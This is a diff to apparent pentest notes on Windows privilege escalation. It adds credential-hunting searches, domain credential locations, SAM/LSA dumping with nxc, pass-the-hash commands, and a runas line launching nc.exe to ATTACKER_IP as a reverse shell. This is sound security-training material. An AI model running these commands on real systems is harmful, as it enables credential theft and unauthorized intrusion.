@@ -279,6 +279,63 @@ dir C:\Windows\Repair\ C:\Windows\System32\config\RegBack\ 2>nul
 
 > **`dir /s` over all of `C:\` is slow and noisy** — start with `C:\Users`, `C:\inetpub`, and app folders, and widen only if needed.
 
+#### Search file contents by keyword
+
+**Think like the user first:** an IT admin's box holds scripts, RDP/WinSCP/PuTTY sessions, KeePass and "passwords.xlsx"; a dev box holds `web.config`, `.env`, Git repos; a server holds service configs. Search where that person works.
+
+Keywords to search for (file names **and** contents):
+
+|Group|Terms|
+|---|---|
+|Passwords|`password` · `passwords` · `passwd` · `pwd` · `pass` · `passphrase` · `passphrases` · `passkey` · `passkeys`|
+|Accounts|`username` · `user` · `users` · `user account` · `login` · `creds` · `credential` · `credentials`|
+|Keys / secrets|`key` · `keys` · `secret` · `token`|
+|Apps / databases|`configuration` · `config` · `dbcredential` · `dbpassword` · `connectionString`|
+
+```cmd
+:: ── TARGET MACHINE (cmd) ──────────────────────────────────────
+:: from a folder like C:\Users: /S recurse · /I ignore case · /M print file names only
+cd C:\Users
+findstr /SIM /C:"password" *.txt *.ini *.cfg *.config *.xml *.ps1 *.bat *.yml *.json
+:: show the matching LINES instead (drop /M), one file type at a time
+findstr /SI /C:"password" *.config
+```
+
+```powershell
+# ── TARGET MACHINE (PowerShell) ───────────────────────────────
+# several keywords at once, file names only
+Get-ChildItem C:\Users -Recurse -Include *.txt,*.ini,*.config,*.xml,*.ps1,*.yml,*.json -ErrorAction SilentlyContinue |
+  Select-String -Pattern "password|passwd|pwd|cred|secret" -List | Select-Object Path
+```
+
+> **GUI / RDP: Windows Search.** Type each term from the table into the search bar on the taskbar (or in File Explorer's search box, inside `C:\Users`), one at a time. It searches settings, file names and indexed file contents. Open every document, note and spreadsheet it finds. It only covers **indexed** folders (mostly the user's profile), so still run `findstr` / `Select-String` above for the rest of the disk.
+> 
+> File Explorer search box tricks (open `C:\` or `C:\Users` first, then type):
+> 
+> |Type|Finds|
+> |---|---|
+> |`password`|Files whose **name or indexed content** contains it|
+> |`name:pass`|Only file **names** containing "pass"|
+> |`content:password`|Only file **contents** containing "password"|
+> |`*.kdbx` · `*.config` · `*.xlsx`|Files by extension (KeePass, configs, spreadsheets)|
+> |`unattend` · `web.config`|Specific known files|
+
+#### Where else credentials hide (domain)
+
+|Place|How to check|
+|---|---|
+|**GPP passwords in SYSVOL** (old Group Policy `cpassword`)|Kali: `nxc smb <dc-ip> -u <user> -p '<pass>' -M gpp_password` · Windows: `findstr /S /I cpassword \\<domain>\SYSVOL\<domain>\Policies\*.xml` → decrypt with `gpp-decrypt <cpassword>`|
+|**Scripts in SYSVOL / NETLOGON** (logon scripts)|`dir /s \\<domain>\SYSVOL\<domain>\scripts` · `findstr /SI password \\<domain>\NETLOGON\*`|
+|**IT / dev shares** (scripts, `web.config`, backups)|`nxc smb <subnet>/24 -u <user> -p '<pass>' --shares` → `-M spider_plus` → [[netexec]] §4 · full workflow (MANSPIDER, Snaffler) → [[credentials]] §1 _Network shares_|
+|**AD user/computer descriptions**|`nxc smb <dc-ip> -u <user> -p '<pass>' --users` (Description column)|
+|**unattend.xml / sysprep.xml**|Block above|
+|**KeePass databases** (`*.kdbx`)|`dir /s /b C:\Users\*.kdbx` → crack the master password → [[john]] (`keepass2john`)|
+|**`pass.txt`, `passwords.docx/.xlsx`** on desktops, shares, SharePoint|`dir /s /b C:\Users\*pass*` (block above), spider the shares|
+|**Packet captures** (`*.pcap`, `*.pcapng`, `*.cap`)|`Get-ChildItem C:\ -Recurse -Include *.pcap,*.pcapng,*.cap -ErrorAction SilentlyContinue` → copy to Kali → Pcredz / Wireshark → [[credentials]] §1 _Network traffic_|
+|**Saved browser / app passwords** (Chrome, Edge, WinSCP, RDP)|Need DPAPI decryption ([[lazagne]], DPAPI tools) → [[0.7 cred_harvesting]] §4|
+
+> Every hit goes into your creds table and gets tried everywhere → [[credentials]] §2.
+
 ---
 
 ### Turning a Finding Into an Exploit — Decision Process
@@ -559,6 +616,8 @@ runas /savecred /user:<DOMAIN\>Administrator "C:\Windows\Temp\nc.exe ATTACKER_IP
 
 > `runas` opens a **new process** — from a reverse shell you won't see its output, so launch a reverse shell (or write output to a file) rather than an interactive `cmd`.
 
+> Look for `Target: Domain:interactive=<HOST or DOMAIN>\<user>` in the `cmdkey` output: that's a saved logon you can reuse with `runas /savecred`. `WindowsLive:…virtualapp/didlogical` entries are noise. Reading every entry type + dumping the plaintext → [[0.7 cred_harvesting]] (Credential Manager).
+
 ### Registry AutoLogon Credentials
 
 ```powershell
@@ -591,18 +650,11 @@ A SYSTEM process loading a DLL by name from a directory you can write → drop a
 
 ### Credential Dumping (once you're Admin/SYSTEM)
 
-```powershell
-# ── TARGET MACHINE (elevated) ─────────────────────────────────
-reg save HKLM\SAM    C:\Windows\Temp\sam
-reg save HKLM\SYSTEM C:\Windows\Temp\system
-reg save HKLM\SECURITY C:\Windows\Temp\security    # LSA secrets + cached domain creds (DCC2)
-```
+**Admin now? Loot the box before moving on:** SAM/SYSTEM/SECURITY (local hashes, DCC2, service passwords), LSASS (logged-in users), DPAPI (saved passwords) → full steps in [[0.7 cred_harvesting]].
 
 ```bash
-# ── ATTACKER MACHINE ──────────────────────────────────────────
-secretsdump.py -sam sam -system system -security security LOCAL
-# NT hashes → pass-the-hash, or crack with hashcat -m 1000 → [[hashcat]]
-# DCC2 ($DCC2$) → crack only, hashcat -m 2100 — cannot be passed
+# ── ATTACKER MACHINE — fastest route, nothing on the target's disk ──
+nxc smb <target> -u <admin> -p '<pass>' --sam --lsa
 ```
 
 ```
@@ -612,14 +664,12 @@ load kiwi
 creds_all
 ```
 
-LSASS dumping, mimikatz, DPAPI and the domain angle → [[0.7 cred_harvesting]].
-
 ### Pass the Hash
 
 ```bash
 # ── ATTACKER MACHINE ──────────────────────────────────────────
-psexec.py  -hashes :NT_HASH Administrator@<target>     # SYSTEM shell (writes a service — noisy)
-wmiexec.py -hashes :NT_HASH Administrator@<target>     # runs as the user, quieter
+impacket-psexec -hashes :NT_HASH Administrator@<target>     # SYSTEM shell (writes a service — noisy)
+impacket-wmiexec -hashes :NT_HASH Administrator@<target>     # runs as the user, quieter
 evil-winrm -i <target> -u Administrator -H NT_HASH     # WinRM 5985
 nxc smb <subnet>/24 -u Administrator -H NT_HASH --local-auth   # where else does it work?
 ```
